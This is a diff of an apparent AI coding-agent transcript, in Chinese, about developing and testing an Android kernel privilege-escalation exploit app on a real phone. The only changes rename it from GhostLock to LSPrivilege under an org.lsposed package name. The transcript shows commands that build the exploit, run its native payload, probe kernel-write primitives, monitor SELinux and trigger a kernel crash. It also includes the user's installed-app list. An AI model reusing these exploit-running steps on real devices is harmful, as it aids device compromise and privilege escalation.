@@ -2398,8 +2398,8 @@ SHA-256：`b894f54cf54b29bad999a04bd2826b5e8191a196a5bf832e5251083a58ea1f4f`
 >
 > <details><summary>Ran 2 commands</summary>
 >
-> - Ran `rustup target add aarch64-linux-android && ./gradlew --no-configuration-cache --no-daemon :app:assembleDebug && adb install -r 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk' && shasum -a 256 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'`
-> - Ran `python3 -c 'import shutil; shutil.rmtree("app/build", ignore_errors=True)' && ./gradlew --no-configuration-cache --no-daemon :app:assembleDebug && adb install -r 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk' && shasum -a 256 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'`
+> - Ran `rustup target add aarch64-linux-android && ./gradlew --no-configuration-cache --no-daemon :app:assembleDebug && adb install -r 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk' && shasum -a 256 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'`
+> - Ran `python3 -c 'import shutil; shutil.rmtree("app/build", ignore_errors=True)' && ./gradlew --no-configuration-cache --no-daemon :app:assembleDebug && adb install -r 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk' && shasum -a 256 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'`
 >
 > </details>
 >
@@ -2682,33 +2682,33 @@ SHA-256：`b894f54cf54b29bad999a04bd2826b5e8191a196a5bf832e5251083a58ea1f4f`
 > {"apps":[{"displayName":"Google Chrome","id":"com.google.Chrome","isRunning":true,"lastUsedDate":810691200,"useCount":2491},{"displayName":"ChatGPT","id":"com.openai.codex","isRunning":true,"lastUsedDate":810691200,"useCount":555},{"displayName":"IntelliJ IDEA","id":"com.jetbrains.intellij","isRunning":true,"lastUsedDate":810691200,"useCount":463},{"displayName":"Telegram","id":"ru.keepcoder.Telegram","isRunning":true,"lastUsedDate":810691200,"useCount":58},{"displayName":"活动监视器","id":"com.apple.ActivityMonitor","isRunning":true,"lastUsedDate":810691200,"useCount":12},{"displayName":"音乐","id":"com.apple.Music","isRunning":true,"lastUsedDate":810691200,"useCount":3},{"displayName":"终端","id":"com.apple.Terminal","isRunning":true,"lastUsedDate":810604800,"useCount":94},{"displayName":"Transmit","id":"com.panic.Transmit","isRunning":true,"lastUsedDate":810604800,"useCount":30},{"displayName":"Discord","id":"com.hnc.Discord","isRunning":true,"lastUsedDate":810604800,"useCount":14},{"displayName":"访达","id":"com.apple.finder","isRunning":true,"lastUsedDate":810604800,"useCount":9},{"displayName":"邮件","id":"com.apple.mail","isRunning":true,"lastUsedDate":810518400,"useCount":3},{"displayName":"Safari浏览器","id":"com.apple.Safari","isRunning":true},{"displayName":"Parallels Desktop","id":"com.parallels.desktop.console","isRunning":false,"lastUsedDate":810691200,"useCount":228},{"displayName":"BuhoLaunchpad","id":"com.drbuho.BuhoLaunchpad.Launcher","isRunning":false,"lastUsedDate":810604800,"useCount":249},{"displayName":"CrossOver","id":"com.codeweavers.CrossOver","isRunning":false,"lastUsedDate":810604800,"useCount":115},{"displayName":"AppCleaner","id":"net.freemacsoft.AppCleaner","isRunning":false,"lastUsedDate":810604800,"useCount":104},{"displayName":"QiuChenAppStore","id":"com.qiuchenly.hayaku.gui","isRunning":false,"lastUsedDate":810604800,"useCount":97},{"displayName":"Surge","id":"com.nssurge.surge-mac","isRunning":false,"lastUsedDate":810604800,"useCount":49},{"displayName":"Visual Studio Code","id":"com.microsoft.VSCode","isRunning":false,"lastUsedDate":810604800,"useCount":46},{"displayName":"Shapr3D","id":"com.shapr3d.shapr","isRunning":false,"lastUsedDate":810604800,"useCount":44},{"displayName":"Tencent Lemon","id":"com.tencent.Lemon","isRunning":false,"lastUsedDate":810604800,"useCount":43},{"displayName":"App Store","id":"com.apple.AppStore","isRunning":false,"lastUsedDate":810604800,"useCount":17},{"displayName":"Hex Fiend","id":"com.ridiculousfish.HexFiend","isRunning":false,"lastUsedDate":810604800,"useCount":15},{"displayName":"Android Studio","id":"com.google.android.studio","isRunning":false,"lastUsedDate":810604800,"useCount":11},{"displayName":"密码","id":"com.apple.Passwords","isRunning":false,"lastUsedDate":810604800,"useCount":6},{"displayName":"BetterDiscord Installer","id":"app.betterdiscord.installer","isRunning":false,"lastUsedDate":810604800,"useCount":6},{"displayName":"图像捕捉","id":"com.apple.Image_Capture","isRunning":false,"lastUsedDate":810604800,"useCount":5},{"displayName":"AirScanScanner","id":"com.apple.AirScanScanner","isRunning":false,"lastUsedDate":810604800,"useCount":1},{"displayName":"Numbers表格","id":"com.apple.Numbers","isRunning":false,"lastUsedDate":810604800,"useCount":1},{"displayName":"CLion","id":"com.jetbrains.CLion","isRunning":false,"lastUsedDate":810518400,"useCount":103},{"displayName":"系统设置","id":"com.apple.systempreferences","isRunning":false,"lastUsedDate":810518400,"useCount":29},{"displayName":"Music Presence","id":"app.musicpresence.desktop","isRunning":false,"lastUsedDate":810518400,"useCount":26},{"displayName":"PyCharm","id":"com.jetbrains.pycharm","isRunning":false,"lastUsedDate":810518400,"useCount":23},{"displayName":"Stay","id":"com.dajiu.stay.pro","isRunning":false,"lastUsedDate":810518400,"useCount":8},{"displayName":"串口(网络)调试助手 Pro","id":"cn.sonwa.SerialPort-Pro","isRunning":false,"lastUsedDate":810518400,"useCount":5},{"displayName":"磁盘工具","id":"com.apple.DiskUtility","isRunning":false,"lastUsedDate":810518400,"useCount":4},{"displayName":"Surge Dashboard","id":"com.nssurge.surge-dashboard","isRunning":false,"lastUsedDate":810518400,"useCount":3},{"displayName":"Microsoft OneNote","id":"com.microsoft.onenote.mac","isRunning":false,"lastUsedDate":810432000,"useCount":38},{"displayName":"备忘录","id":"com.apple.Notes","isRunning":false,"lastUsedDate":810432000,"useCount":11},{"displayName":"Microsoft Word","id":"com.microsoft.Word","isRunning":false,"lastUsedDate":810432000,"useCount":10},{"displayName":"微信","id":"com.tencent.xinWeChat","isRunning":false,"lastUsedDate":810259200,"useCount":1546},{"displayName":"QQ","id":"com.tencent.qq","isRunning":false,"lastUsedDate":810259200,"useCount":44},{"displayName":"MuMuPlayer Pro","id":"com.netease.mumu.nemux-global","isRunning":false,"lastUsedDate":810172800,"useCount":38},{"displayName":"MotrixNext","id":"com.motrix.next","isRunning":false,"lastUsedDate":810086400,"useCount":16},{"displayName":"百度网盘","id":"com.baidu.BaiduNetdisk-mac","isRunning":false,"lastUsedDate":810000000,"useCount":167},{"displayName":"Pixelmator Pro","id":"com.apple.pixelmator","isRunning":false,"lastUsedDate":809654400,"useCount":423},{"displayName":"Capture One","id":"com.captureone.captureone16","isRunning":false,"lastUsedDate":809654400,"useCount":15},{"displayName":"Adobe Photoshop 2026","id":"com.adobe.Photoshop","isRunning":false,"lastUsedDate":809654400,"useCount":8},{"displayName":"Steam","id":"com.valvesoftware.steam","isRunning":false,"lastUsedDate":809568000,"useCount":473}],"browsers":[]}
 > ```
 >
-> - Ran `adb shell cmd package resolve-activity --brief com.ghostlock.app
-> adb shell monkey -p com.ghostlock.app -c android.intent.category.LAUNCHER 1 >/dev/null
+> - Ran `adb shell cmd package resolve-activity --brief org.lsposed.lsprivilege
+> adb shell monkey -p org.lsposed.lsprivilege -c android.intent.category.LAUNCHER 1 >/dev/null
 > sleep 2
-> adb shell uiautomator dump /sdcard/ghostlock-ui.xml >/dev/null && adb shell cat /sdcard/ghostlock-ui.xml`
+> adb shell uiautomator dump /sdcard/lsprivilege-ui.xml >/dev/null && adb shell cat /sdcard/lsprivilege-ui.xml`
 >
-> - Ran `adb shell pm list packages | rg com.ghostlock || true
+> - Ran `adb shell pm list packages | rg org.lsposed.lsprivilege || true
 > ls "$HOME/Library/Android/sdk/build-tools" | tail -5
-> find "$HOME/Library/Android/sdk/build-tools" -name aapt -type f | tail -1 | while read p; do "$p" dump badging 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk' | head -4; done
-> unzip -l 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk' | head -20`
+> find "$HOME/Library/Android/sdk/build-tools" -name aapt -type f | tail -1 | while read p; do "$p" dump badging 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk' | head -4; done
+> unzip -l 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk' | head -20`
 >
-> - Ran `find "$HOME/Library/Android/sdk/build-tools" -name aapt -type f | tail -1 | while read p; do "$p" dump badging 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk' | rg 'launchable|activity'; done
-> adb shell dumpsys package com.ghostlock.app | rg -A5 -B3 'Activity|MAIN|Launcher|com.ghostlock' | head -100`
+> - Ran `find "$HOME/Library/Android/sdk/build-tools" -name aapt -type f | tail -1 | while read p; do "$p" dump badging 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk' | rg 'launchable|activity'; done
+> adb shell dumpsys package org.lsposed.lsprivilege | rg -A5 -B3 'Activity|MAIN|Launcher|org.lsposed.lsprivilege' | head -100`
 >
-> - Ran `adb shell am start -n com.ghostlock.app/.ui.MainActivity
+> - Ran `adb shell am start -n org.lsposed.lsprivilege/.ui.MainActivity
 > sleep 2
-> adb shell uiautomator dump /sdcard/ghostlock-ui.xml >/dev/null
-> adb shell cat /sdcard/ghostlock-ui.xml`
+> adb shell uiautomator dump /sdcard/lsprivilege-ui.xml >/dev/null
+> adb shell cat /sdcard/lsprivilege-ui.xml`
 >
-> - Ran `adb shell 'am get-current-user; pm list users; pm path com.ghostlock.app; cmd package resolve-activity --brief --user 0 -a android.intent.action.MAIN -c android.intent.category.LAUNCHER com.ghostlock.app; pm list packages --user 0 | grep ghostlock'`
+> - Ran `adb shell 'am get-current-user; pm list users; pm path org.lsposed.lsprivilege; cmd package resolve-activity --brief --user 0 -a android.intent.action.MAIN -c android.intent.category.LAUNCHER org.lsposed.lsprivilege; pm list packages --user 0 | grep lsprivilege'`
 >
-> - Ran `AAPT=$(find "$HOME/Library/Android/sdk/build-tools" -name aapt -type f | tail -1); "$AAPT" dump xmltree 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk' AndroidManifest.xml | sed -n '1,180p'
-> adb shell dumpsys package com.ghostlock.app | sed -n '/Activity Resolver Table:/,/Receiver Resolver Table:/p'`
+> - Ran `AAPT=$(find "$HOME/Library/Android/sdk/build-tools" -name aapt -type f | tail -1); "$AAPT" dump xmltree 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk' AndroidManifest.xml | sed -n '1,180p'
+> adb shell dumpsys package org.lsposed.lsprivilege | sed -n '/Activity Resolver Table:/,/Receiver Resolver Table:/p'`
 >
-> - Ran `adb shell 'pm enable --user 0 com.ghostlock.app; pm enable --user 0 com.ghostlock.app/.ui.MainActivity; cmd package set-stopped-state --user 0 com.ghostlock.app false 2>/dev/null || true; am start --user 0 -a android.intent.action.MAIN -c android.intent.category.LAUNCHER -p com.ghostlock.app'`
+> - Ran `adb shell 'pm enable --user 0 org.lsposed.lsprivilege; pm enable --user 0 org.lsposed.lsprivilege/.ui.MainActivity; cmd package set-stopped-state --user 0 org.lsposed.lsprivilege false 2>/dev/null || true; am start --user 0 -a android.intent.action.MAIN -c android.intent.category.LAUNCHER -p org.lsposed.lsprivilege'`
 >
-> - Ran `adb shell dumpsys package com.ghostlock.app | rg -n 'enabledComponents|disabledComponents|User 0' -A12
-> adb shell cmd package query-activities --brief --user 0 -a android.intent.action.MAIN -c android.intent.category.LAUNCHER 2>&1 | rg ghostlock || true`
+> - Ran `adb shell dumpsys package org.lsposed.lsprivilege | rg -n 'enabledComponents|disabledComponents|User 0' -A12
+> adb shell cmd package query-activities --brief --user 0 -a android.intent.action.MAIN -c android.intent.category.LAUNCHER 2>&1 | rg lsprivilege || true`
 >
 > </details>
 >
@@ -2716,38 +2716,38 @@ SHA-256：`b894f54cf54b29bad999a04bd2826b5e8191a196a5bf832e5251083a58ea1f4f`
 >
 > <details><summary>Ran 6 commands</summary>
 >
-> - Ran `mkdir -p /tmp/ghostlock-app-backup && adb exec-out run-as com.ghostlock.app tar -cf - files 2>/dev/null > /tmp/ghostlock-app-backup/files.tar || true
-> ls -lh /tmp/ghostlock-app-backup/files.tar
-> adb uninstall com.ghostlock.app
-> adb install 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'
-> adb shell cmd package resolve-activity --brief -a android.intent.action.MAIN -c android.intent.category.LAUNCHER com.ghostlock.app`
-> - Ran `adb shell 'pm list packages -d | grep ghostlock; pm list packages -e | grep ghostlock; dumpsys package com.ghostlock.app | grep "User 0" -A4; dumpsys activity activities | grep mCurrentUser; getprop ro.build.version.release; getprop ro.build.version.sdk'
-> adb shell pm enable com.ghostlock.app >/dev/null
-> adb shell am start -W -n 'com.ghostlock.app/.ui.MainActivity' 2>&1`
-> - Ran `adb shell 'dumpsys package com.ghostlock.app | grep "User 0" -A4; pm list packages -d | grep ghostlock; pm list packages -e | grep ghostlock; cmd package resolve-activity --brief -a android.intent.action.MAIN -c android.intent.category.LAUNCHER com.ghostlock.app'`
-> - Ran `adb shell cmd package resolve-activity --brief -a android.intent.action.MAIN -c android.intent.category.LAUNCHER com.ghostlock.app; adb shell am start -W -n com.ghostlock.app/.ui.MainActivity`
-> - Ran `adb shell 'cmd user is-user-unlocked 0; dumpsys window | grep -E "mDreamingLockscreen|isStatusBarKeyguard|showing=" | head; getprop sys.user.0.ce_available; ls -ld /data/user/0/com.ghostlock.app 2>&1'`
-> - Ran `adb shell 'pm default-state com.ghostlock.app; pm clear --cache-only com.ghostlock.app 2>/dev/null || true; cmd package compile -m verify -f com.ghostlock.app; cmd package resolve-activity --brief -a android.intent.action.MAIN -c android.intent.category.LAUNCHER com.ghostlock.app; am start -W -n com.ghostlock.app/.ui.MainActivity'`
+> - Ran `mkdir -p /tmp/lsprivilege-app-backup && adb exec-out run-as org.lsposed.lsprivilege tar -cf - files 2>/dev/null > /tmp/lsprivilege-app-backup/files.tar || true
+> ls -lh /tmp/lsprivilege-app-backup/files.tar
+> adb uninstall org.lsposed.lsprivilege
+> adb install 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'
+> adb shell cmd package resolve-activity --brief -a android.intent.action.MAIN -c android.intent.category.LAUNCHER org.lsposed.lsprivilege`
+> - Ran `adb shell 'pm list packages -d | grep lsprivilege; pm list packages -e | grep lsprivilege; dumpsys package org.lsposed.lsprivilege | grep "User 0" -A4; dumpsys activity activities | grep mCurrentUser; getprop ro.build.version.release; getprop ro.build.version.sdk'
+> adb shell pm enable org.lsposed.lsprivilege >/dev/null
+> adb shell am start -W -n 'org.lsposed.lsprivilege/.ui.MainActivity' 2>&1`
+> - Ran `adb shell 'dumpsys package org.lsposed.lsprivilege | grep "User 0" -A4; pm list packages -d | grep lsprivilege; pm list packages -e | grep lsprivilege; cmd package resolve-activity --brief -a android.intent.action.MAIN -c android.intent.category.LAUNCHER org.lsposed.lsprivilege'`
+> - Ran `adb shell cmd package resolve-activity --brief -a android.intent.action.MAIN -c android.intent.category.LAUNCHER org.lsposed.lsprivilege; adb shell am start -W -n org.lsposed.lsprivilege/.ui.MainActivity`
+> - Ran `adb shell 'cmd user is-user-unlocked 0; dumpsys window | grep -E "mDreamingLockscreen|isStatusBarKeyguard|showing=" | head; getprop sys.user.0.ce_available; ls -ld /data/user/0/org.lsposed.lsprivilege 2>&1'`
+> - Ran `adb shell 'pm default-state org.lsposed.lsprivilege; pm clear --cache-only org.lsposed.lsprivilege 2>/dev/null || true; cmd package compile -m verify -f org.lsposed.lsprivilege; cmd package resolve-activity --brief -a android.intent.action.MAIN -c android.intent.category.LAUNCHER org.lsposed.lsprivilege; am start -W -n org.lsposed.lsprivilege/.ui.MainActivity'`
 >
 > </details>
 </details>
 
-手机重启后仍处于锁屏状态，用户数据尚未解锁，因此系统无法启动 GhostLock。请先手动解锁手机；解锁后我会自动执行测试。
+手机重启后仍处于锁屏状态，用户数据尚未解锁，因此系统无法启动 LSPrivilege。请先手动解锁手机；解锁后我会自动执行测试。
 
 > 解锁了
-> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/build.gradle.kts)
+> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/build.gradle.kts)
 
 <details><summary>10 previous messages</summary>
 
-> 已检测到解锁后我会直接启动 GhostLock、点击执行，并同步监控 native 日志、SELinux 状态和设备重启。
+> 已检测到解锁后我会直接启动 LSPrivilege、点击执行，并同步监控 native 日志、SELinux 状态和设备重启。
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `adb shell cmd package resolve-activity --brief -a android.intent.action.MAIN -c android.intent.category.LAUNCHER com.ghostlock.app
-> adb shell am start -W -n com.ghostlock.app/.ui.MainActivity
+> - Ran `adb shell cmd package resolve-activity --brief -a android.intent.action.MAIN -c android.intent.category.LAUNCHER org.lsposed.lsprivilege
+> adb shell am start -W -n org.lsposed.lsprivilege/.ui.MainActivity
 > sleep 2
-> adb shell uiautomator dump /sdcard/ghostlock-ui.xml >/dev/null
-> adb shell cat /sdcard/ghostlock-ui.xml`
+> adb shell uiautomator dump /sdcard/lsprivilege-ui.xml >/dev/null
+> adb shell cat /sdcard/lsprivilege-ui.xml`
 >
 > </details>
 >
@@ -2757,25 +2757,25 @@ SHA-256：`b894f54cf54b29bad999a04bd2826b5e8191a196a5bf832e5251083a58ea1f4f`
 >
 > <details><summary>Explored 5 files, 2 searches</summary>
 >
-> - Read `./app/src/main/kotlin/com/ghostlock/app/data/AndroidGhostlockRepository.kt`
+> - Read `./app/src/main/kotlin/org/lsposed/lsprivilege/data/AndroidLSPrivilegeRepository.kt`
 > - Searched for `fun main|int main|run_exploit\(` in `main.c`
 > - Read `./src/core/main.c`
-> - Searched for `runExploit|ProcessBuilder|GHOSTLOCK|libghostlock|cpu_pair|CORE` in `AndroidGhostlockRepository.kt`
-> - Read `./app/src/main/kotlin/com/ghostlock/app/data/AndroidGhostlockRepository.kt`
-> - Read `./app/src/main/kotlin/com/ghostlock/app/data/AndroidGhostlockRepository.kt`
-> - Read `./app/src/main/kotlin/com/ghostlock/app/data/AndroidGhostlockRepository.kt`
+> - Searched for `runExploit|ProcessBuilder|LSPRIVILEGE|liblsprivilege|cpu_pair|CORE` in `AndroidLSPrivilegeRepository.kt`
+> - Read `./app/src/main/kotlin/org/lsposed/lsprivilege/data/AndroidLSPrivilegeRepository.kt`
+> - Read `./app/src/main/kotlin/org/lsposed/lsprivilege/data/AndroidLSPrivilegeRepository.kt`
+> - Read `./app/src/main/kotlin/org/lsposed/lsprivilege/data/AndroidLSPrivilegeRepository.kt`
 >
 > </details>
 >
-> - Ran `LIBDIR=$(adb shell dumpsys package com.ghostlock.app | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r'); adb shell "run-as com.ghostlock.app sh -c 'cd files && : > .ghostlock_native.log && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 \"$LIBDIR/libghostlock.so\" >> .ghostlock_native.log 2>&1'"`
+> - Ran `LIBDIR=$(adb shell dumpsys package org.lsposed.lsprivilege | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r'); adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && : > .lsprivilege_native.log && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 \"$LIBDIR/liblsprivilege.so\" >> .lsprivilege_native.log 2>&1'"`
 >
-> - Ran `adb shell 'getprop sys.boot_completed; cat /sys/fs/selinux/enforce; pidof libghostlock.so; run-as com.ghostlock.app cat files/.ghostlock_native.log 2>&1'`
+> - Ran `adb shell 'getprop sys.boot_completed; cat /sys/fs/selinux/enforce; pidof liblsprivilege.so; run-as org.lsposed.lsprivilege cat files/.lsprivilege_native.log 2>&1'`
 >
-> - Ran `LIBDIR=$(adb shell dumpsys package com.ghostlock.app | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r'); echo "$LIBDIR"; adb shell "run-as com.ghostlock.app sh -c 'find \"$LIBDIR\" -maxdepth 3 -type f -print 2>&1'"`
+> - Ran `LIBDIR=$(adb shell dumpsys package org.lsposed.lsprivilege | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r'); echo "$LIBDIR"; adb shell "run-as org.lsposed.lsprivilege sh -c 'find \"$LIBDIR\" -maxdepth 3 -type f -print 2>&1'"`
 >
-> - Ran `LIBDIR=$(adb shell dumpsys package com.ghostlock.app | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r'); adb shell "run-as com.ghostlock.app sh -c 'cd files && : > .ghostlock_native.log && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 \"$LIBDIR/arm64/libghostlock.so\" >> .ghostlock_native.log 2>&1'"`
+> - Ran `LIBDIR=$(adb shell dumpsys package org.lsposed.lsprivilege | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r'); adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && : > .lsprivilege_native.log && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 \"$LIBDIR/arm64/liblsprivilege.so\" >> .lsprivilege_native.log 2>&1'"`
 >
-> - Ran `adb shell 'run-as com.ghostlock.app cat files/.ghostlock_native.log 2>&1; echo ---; cat /sys/fs/selinux/enforce; pidof libghostlock.so'`
+> - Ran `adb shell 'run-as org.lsposed.lsprivilege cat files/.lsprivilege_native.log 2>&1; echo ---; cat /sys/fs/selinux/enforce; pidof liblsprivilege.so'`
 >
 > </details>
 >
@@ -2784,12 +2784,12 @@ SHA-256：`b894f54cf54b29bad999a04bd2826b5e8191a196a5bf832e5251083a58ea1f4f`
 > <details><summary>Explored 4 files, 3 searches</summary>
 >
 > - Searched for `trigger_adj_pi|sched_setattr|SCHED_` in `poc_mcastv2.c`
-> - Read `/private/tmp/ghostlock-research/adapt/poc-mcast/poc_mcastv2.c`
-> - Read `/private/tmp/ghostlock-research/adapt/poc-mcast/poc_mcastv2.c`
+> - Read `/private/tmp/lsprivilege-research/adapt/poc-mcast/poc_mcastv2.c`
+> - Read `/private/tmp/lsprivilege-research/adapt/poc-mcast/poc_mcastv2.c`
 > - Searched for `struct sched_attr|SYS_sched_setattr` in `poc_mcastv2.c`
 > - Searched for `k_ghost_task|fake_task|build_fake|memset.*fake|write_kernel|k_fake_lock` in `poc_mcastv2.c`
-> - Read `/private/tmp/ghostlock-research/adapt/poc-mcast/poc_mcastv2.c`
-> - Read `/private/tmp/ghostlock-research/adapt/exploit-finale/src/stamp_registry.c`
+> - Read `/private/tmp/lsprivilege-research/adapt/poc-mcast/poc_mcastv2.c`
+> - Read `/private/tmp/lsprivilege-research/adapt/exploit-finale/src/stamp_registry.c`
 >
 > </details>
 >
@@ -2797,8 +2797,8 @@ SHA-256：`b894f54cf54b29bad999a04bd2826b5e8191a196a5bf832e5251083a58ea1f4f`
 >
 > <details><summary>Ran 2 commands</summary>
 >
-> - Ran `LIBDIR=$(adb shell dumpsys package com.ghostlock.app | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r'); adb shell "run-as com.ghostlock.app sh -c 'cd files && : > .ghostlock_native.log && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD \"$LIBDIR/arm64/libghostlock.so\" >> .ghostlock_native.log 2>&1'"`
-> - Ran `adb shell 'echo boot=$(getprop sys.boot_completed) enforce=$(cat /sys/fs/selinux/enforce 2>/dev/null); run-as com.ghostlock.app tail -35 files/.ghostlock_native.log'`
+> - Ran `LIBDIR=$(adb shell dumpsys package org.lsposed.lsprivilege | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r'); adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && : > .lsprivilege_native.log && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD \"$LIBDIR/arm64/liblsprivilege.so\" >> .lsprivilege_native.log 2>&1'"`
+> - Ran `adb shell 'echo boot=$(getprop sys.boot_completed) enforce=$(cat /sys/fs/selinux/enforce 2>/dev/null); run-as org.lsposed.lsprivilege tail -35 files/.lsprivilege_native.log'`
 >
 > </details>
 >
@@ -2813,10 +2813,10 @@ SHA-256：`b894f54cf54b29bad999a04bd2826b5e8191a196a5bf832e5251083a58ea1f4f`
 
 0/1 CPU 组合导致内核重启；3/4 则稳定但不产生写入。设备已恢复，SELinux 仍为 enforcing。
 
-请再次解锁手机，以便读取崩溃前的 `.ghostlock_native.log`。
+请再次解锁手机，以便读取崩溃前的 `.lsprivilege_native.log`。
 
 > 解锁了
-> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/build.gradle.kts)
+> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/build.gradle.kts)
 
 <details><summary>22 previous messages</summary>
 
@@ -2824,7 +2824,7 @@ SHA-256：`b894f54cf54b29bad999a04bd2826b5e8191a196a5bf832e5251083a58ea1f4f`
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `adb shell 'run-as com.ghostlock.app cat files/.ghostlock_native.log 2>&1; echo ---STATE---; cat /sys/fs/selinux/enforce; getprop sys.boot_completed; uptime'`
+> - Ran `adb shell 'run-as org.lsposed.lsprivilege cat files/.lsprivilege_native.log 2>&1; echo ---STATE---; cat /sys/fs/selinux/enforce; getprop sys.boot_completed; uptime'`
 >
 > </details>
 >
@@ -2832,7 +2832,7 @@ SHA-256：`b894f54cf54b29bad999a04bd2826b5e8191a196a5bf832e5251083a58ea1f4f`
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `LIBDIR=$(adb shell dumpsys package com.ghostlock.app | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r'); adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_515_PHASE1_PROBE=1 \"$LIBDIR/arm64/libghostlock.so\" 2>&1'"`
+> - Ran `LIBDIR=$(adb shell dumpsys package org.lsposed.lsprivilege | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r'); adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_515_PHASE1_PROBE=1 \"$LIBDIR/arm64/liblsprivilege.so\" 2>&1'"`
 >
 > </details>
 >
@@ -2840,7 +2840,7 @@ SHA-256：`b894f54cf54b29bad999a04bd2826b5e8191a196a5bf832e5251083a58ea1f4f`
 >
 > <details><summary>Ran 2 commands</summary>
 >
-> - Ran `mkdir -p runlogs; LIBDIR=$(adb shell dumpsys package com.ghostlock.app | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r'); adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD \"$LIBDIR/arm64/libghostlock.so\" 2>&1'" | tee runlogs/xperia_01_w1_stream.log`
+> - Ran `mkdir -p runlogs; LIBDIR=$(adb shell dumpsys package org.lsposed.lsprivilege | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r'); adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD \"$LIBDIR/arm64/liblsprivilege.so\" 2>&1'" | tee runlogs/xperia_01_w1_stream.log`
 > - Ran `adb shell 'echo boot=$(getprop sys.boot_completed) enforce=$(cat /sys/fs/selinux/enforce); uptime' && wc -c runlogs/xperia_01_w1_stream.log`
 >
 > </details>
@@ -2851,8 +2851,8 @@ SHA-256：`b894f54cf54b29bad999a04bd2826b5e8191a196a5bf832e5251083a58ea1f4f`
 >
 > - Ran `python3 - <<'PY'
     > from pathlib import Path
-    > A=Path('/Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/kernel.Image').read_bytes()[0x1777904:0x1778dc4]
-    > B=Path('/private/tmp/ghostlock-research/adapt/Target/kernel_5-15-180').read_bytes()[0x1770fa4:0x1772464]
+    > A=Path('/Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/kernel.Image').read_bytes()[0x1777904:0x1778dc4]
+    > B=Path('/private/tmp/lsprivilege-research/adapt/Target/kernel_5-15-180').read_bytes()[0x1770fa4:0x1772464]
     > print(len(A),len(B),sum(x!=y for x,y in zip(A,B)))
 > # differing 4-byte instructions grouped into runs
 > D=[i for i in range(0,len(A),4) if A[i:i+4]!=B[i:i+4]]
@@ -2862,19 +2862,19 @@ SHA-256：`b894f54cf54b29bad999a04bd2826b5e8191a196a5bf832e5251083a58ea1f4f`
 >  else:r[-1].append(i)
